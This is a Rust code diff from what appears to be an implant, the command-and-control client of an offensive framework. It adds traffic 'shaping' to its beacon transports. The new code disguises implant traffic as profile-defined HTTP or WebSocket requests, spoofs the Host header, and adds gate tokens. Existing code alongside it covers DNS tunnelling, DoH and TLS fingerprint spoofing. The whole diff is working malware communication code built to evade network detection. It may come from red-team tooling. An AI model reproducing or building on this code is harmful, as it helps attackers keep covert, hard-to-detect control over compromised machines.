@@ -13,6 +13,7 @@ use crate::config::EndpointState;
 use crate::dnstunnel;
 use crate::dohwire;
 use crate::proxy::{self, BoxStream, ProxyConfig};
+use crate::shaping;
 use crate::tls::TlsFingerprintConfig;
 use crate::ws::{build_action_frame, decode_gateway_reply, WsClient};
 
@@ -112,6 +113,21 @@ fn tcp_carrier_addr(raw: &str) -> Result<(String, u16), String> {
     Ok((u.host_str().unwrap_or_default().to_string(), u.port().unwrap_or(0)))
 }
 
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum ShapingMode {
+    Edge,
+    Beacon,
+}
+
+#[derive(Clone, Copy)]
+pub struct ShapingCtx<'a> {
+    pub profile: &'a shaping::Profile,
+    pub gate_key: &'a [u8],
+    pub listener_id: &'a str,
+    pub version: u32,
+    pub mode: ShapingMode,
+}
+
 pub struct CarrierState {
     pub proxy: Option<ProxyConfig>,
     pub tls_fp: Option<TlsFingerprintConfig>,
@@ -137,6 +153,10 @@ impl CarrierState {
         self.tcp = None;
     }
 
+    pub fn close_ws(&mut self) {
+        self.ws = None;
+    }
+
     pub async fn post(
         &mut self,
         http: &reqwest::Client,
@@ -144,14 +164,168 @@ impl CarrierState {
         path: &str,
         body: Vec<u8>,
         transport_id: Option<&str>,
+        shape: Option<ShapingCtx<'_>>,
     ) -> Result<(Vec<u8>, u16), String> {
         match ep.transport.as_str() {
             "tcp" => self.post_tcp(ep, body, transport_id).await,
             "doh" | "dohs" => self.post_doh(http, ep, body, transport_id).await,
-            "ws" | "wss" => self.post_ws(ep, body, transport_id).await,
             "dns" => self.post_dns(ep, body, transport_id).await,
-            _ => self.post_http(http, ep, path, body, transport_id).await,
+            transport => {
+                if let Some(ctx) = shape {
+                    let ws_mode = matches!(transport, "ws" | "wss" | "edge-ws")
+                        || (transport.is_empty() && ep.url.to_lowercase().starts_with("ws"))
+                        || ((ep.url.to_lowercase().starts_with("ws://")
+                            || ep.url.to_lowercase().starts_with("wss://"))
+                            && matches!(transport, "" | "edge"));
+                    if ws_mode {
+                        self.post_shaped_ws(ep, body, transport_id, ctx).await
+                    } else {
+                        self.post_shaped_http(http, ep, body, transport_id, ctx).await
+                    }
+                } else if matches!(transport, "ws" | "wss" | "edge-ws") {
+                    self.post_ws(ep, body, transport_id).await
+                } else {
+                    self.post_http(http, ep, path, body, transport_id).await
+                }
+            }
         }
+    }
+
+    async fn post_shaped_http(
+        &self,
+        http: &reqwest::Client,
+        ep: &EndpointState,
+        body: Vec<u8>,
+        transport_id: Option<&str>,
+        ctx: ShapingCtx<'_>,
+    ) -> Result<(Vec<u8>, u16), String> {
+        let now_ms = std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .map(|d| d.as_millis() as i64)
+            .unwrap_or(0);
+        let shaped = shaping::encode_request(ctx.profile, ctx.gate_key, ctx.listener_id, ctx.version, &body, now_ms)?;
+        let mut url = format!("{}{}", ep.url.trim_end_matches('/'), shaped.path);
+        if !shaped.query.is_empty() {
+            url.push('?');
+            url.push_str(&shaped.query);
+        }
+        let method = reqwest::Method::from_bytes(shaped.method.as_bytes())
+            .map_err(|e| format!("implant: shaped method {:?}: {e}", shaped.method))?;
+        let mut req = http.request(method, &url);
+        for (k, v) in &shaped.header {
+            if k.eq_ignore_ascii_case("host") {
+                continue;
+            }
+            req = req.header(k, v);
+        }
+        if !shaped.host.is_empty() {
+            req = req.header(reqwest::header::HOST, &shaped.host);
+        }
+        if let Some(tid) = transport_id {
+            req = req.header("X-CS-Transport", tid);
+        }
+        let resp = req
+            .body(shaped.body)
+            .send()
+            .await
+            .map_err(|e| format!("implant: shaped post: {e}"))?;
+        let status = resp.status().as_u16();
+        let data = resp
+            .bytes()
+            .await
+            .map_err(|e| format!("implant: shaped read response: {e}"))?
+            .to_vec();
+        if !(200..300).contains(&status) {
+            if ctx.mode == ShapingMode::Beacon {
+                return Ok((data, status));
+            }
+            return Err(format!("implant: edge response status {status}"));
+        }
+        let decoded = shaping::decode_response_payload(ctx.profile, &data)
+            .map_err(|e| format!("implant: invalid shaped response: {e}"))?;
+        Ok((decoded, status))
+    }
+
+    async fn post_shaped_ws(
+        &mut self,
+        ep: &EndpointState,
+        body: Vec<u8>,
+        transport_id: Option<&str>,
+        ctx: ShapingCtx<'_>,
+    ) -> Result<(Vec<u8>, u16), String> {
+        let profile = ctx.profile;
+        if !profile.method_allowed("GET") {
+            return Err("implant: edge ws profile does not allow GET".into());
+        }
+        if profile.paths.is_empty() {
+            return Err("implant: edge ws profile has no paths".into());
+        }
+        let ws_base = format!("{}{}", ep.url.trim_end_matches('/'), profile.paths[0]);
+        let host = profile.default_request_host();
+        let cache_key = format!("shaped|{ws_base}|{host}|{}|{:?}", ctx.version, ctx.mode);
+        if self.ws.as_ref().map(|(k, _)| k != &cache_key).unwrap_or(true) {
+            self.ws = None;
+            let now_secs = std::time::SystemTime::now()
+                .duration_since(std::time::UNIX_EPOCH)
+                .map(|d| d.as_secs() as i64)
+                .unwrap_or(0);
+            let (token, _) = shaping::generate_gate_token(profile, ctx.gate_key, ctx.listener_id, ctx.version, now_secs)?;
+            let mut headers: Vec<(String, String)> = Vec::new();
+            if !host.is_empty() {
+                headers.push(("Host".into(), host.clone()));
+            }
+            let mut dial_url = ws_base.clone();
+            if profile.gate.token_in == shaping::TOKEN_IN_QUERY {
+                let sep = if dial_url.contains('?') { '&' } else { '?' };
+                let encoded_token: String =
+                    url::form_urlencoded::byte_serialize(token.as_bytes()).collect();
+                dial_url.push_str(&format!("{sep}{}={encoded_token}", profile.gate.token_param));
+            } else {
+                headers.push((profile.gate.token_header.clone(), token));
+            }
+            let client = tokio::time::timeout(
+                Duration::from_secs(20),
+                WsClient::connect(&dial_url, &headers, self.tls_fp.as_ref(), self.proxy.as_ref()),
+            )
+            .await
+            .map_err(|_| format!("implant: edge ws dial {dial_url}: timeout"))?
+            .map_err(|e| format!("implant: edge ws dial {dial_url}: {e}"))?;
+            self.ws = Some((cache_key, client));
+        }
+        let frame = build_action_frame(&body, transport_id);
+        let now_ms = std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .map(|d| d.as_millis() as i64)
+            .unwrap_or(0);
+        let shaped = shaping::encode_request(profile, ctx.gate_key, ctx.listener_id, ctx.version, &frame, now_ms)?;
+        let ws = &mut self.ws.as_mut().expect("ws cached").1;
+        let raw = match ws.exchange_raw(&shaped.body).await {
+            Ok(r) => r,
+            Err(e) => {
+                self.ws = None;
+                return Err(format!("implant: edge ws exchange: {e}"));
+            }
+        };
+        let decoded = match shaping::decode_response_payload(profile, &raw) {
+            Ok(d) => d,
+            Err(e) => {
+                self.ws = None;
+                return Err(format!("implant: invalid shaped ws response: {e}"));
+            }
+        };
+        let (out, status, err_msg) = decode_gateway_reply(&decoded);
+        if status == 500 && err_msg == "bad ws response prefix" && !decoded.is_empty() {
+            // Edge backhaul WebSocket success replies carry the raw protobuf
+            // payload without the gateway's 0x00 status prefix (edge errors
+            // still use 0x01+status+message). Gateway WS replies include the
+            // prefix, so accept both shapes.
+            return Ok((decoded, 200));
+        }
+        if status != 200 {
+            self.ws = None;
+            return Ok((err_msg.into_bytes(), status));
+        }
+        Ok((out, status))
     }
 
     async fn post_http(
